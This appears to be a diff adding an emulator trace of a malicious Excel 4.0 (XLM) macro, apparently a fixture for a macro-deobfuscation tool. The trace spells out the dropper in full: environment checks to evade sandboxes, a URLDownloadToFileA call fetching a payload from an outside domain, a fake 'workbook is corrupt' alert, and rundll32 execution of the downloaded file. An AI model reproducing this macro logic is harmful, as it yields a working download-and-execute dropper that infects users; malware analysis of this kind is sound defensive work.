@@ -1,0 +1,25 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: LBGE0AyK3r!J1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: LBGE0AyK3r!J1
+XLM:J1                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(13)<770, CLOSE(FALSE),)",K2)
+XLM:J2                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(14)<381, CLOSE(FALSE),)",K3)
+XLM:J3                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(19),,CLOSE(TRUE))",K4)
+XLM:J4                                           , FullEvaluation    , FORMULA("=IF(GET.WORKSPACE(42),,CLOSE(TRUE))",K5)
+XLM:J5                                           , FullEvaluation    , FORMULA("=IF(ISNUMBER(SEARCH(""Windows"",GET.WORKSPACE(1))), ,CLOSE(TRUE))",K6)
+XLM:J6                                           , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCJJ"",0,""https://fbknuele.pw/ajt1eg4fh3a"",""c:\Users\Public\awefwef.html"",0,0)",K7)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://fbknuele.pw/ajt1eg4fh3a","c:\Users\Public\awefwef.html",0,0) -> 0 [PartialEvaluation]
+XLM:J7                                           , FullEvaluation    , FORMULA("=ALERT(""The workbook cannot be opened or repaired by Microsoft Excel because it's corrupt."",2)",K8)
+XLM:J8                                           , FullEvaluation    , FORMULA("=CALL(""Shell32"",""ShellExecuteA"",""JJCCCJJ"",0,""open"",""C:\Windows\system32\rundll32.exe"",""c:\Users\Public\awefwef.html,DllRegisterServer"",0,5)",K9)
+WINRT                                            , CallDLL           , shell32.ShellExecuteA(0,"open","C:\Windows\system32\rundll32.exe","c:\Users\Public\awefwef.html,DllRegisterServer",0,5) -> 0 [PartialEvaluation]
+XLM:J9                                           , FullEvaluation    , FORMULA("=CLOSE(FALSE)",K10)
+XLM:J10                                          , PartialEvaluation , WORKBOOK.HIDE("LBGE0AyK3r",true)
+XLM:J11                                          , FullEvaluation    , GOTO(LBGE0AyK3r!K2)
+XLM:K2                                           , FullEvaluation    , IF(GET.WORKSPACE(13)<770,CLOSE(FALSE),)
+XLM:K3                                           , FullEvaluation    , IF(GET.WORKSPACE(14)<381,CLOSE(FALSE),)
+XLM:K4                                           , FullEvaluation    , IF(GET.WORKSPACE(19),,CLOSE(TRUE))
+XLM:K5                                           , FullEvaluation    , IF(GET.WORKSPACE(42),,CLOSE(TRUE))
+XLM:K6                                           , FullEvaluation    , IF(ISNUMBER(SEARCH("Windows",GET.WORKSPACE(1))),,CLOSE(TRUE))
+XLM:K7                                           , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCJJ",0,"https://fbknuele.pw/ajt1eg4fh3a","c:\Users\Public\awefwef.html",0,0)
+XLM:K8                                           , HostAction        , ALERT("The workbook cannot be opened or repaired by Microsoft Excel because it's corrupt.",2)
+XLM:K9                                           , HostAction        , CALL("Shell32","ShellExecuteA","JJCCCJJ",0,"open","C:\Windows\system32\rundll32.exe","c:\Users\Public\awefwef.html,DllRegisterServer",0,5)
+XLM:K10                                          , End               , CLOSE(FALSE)
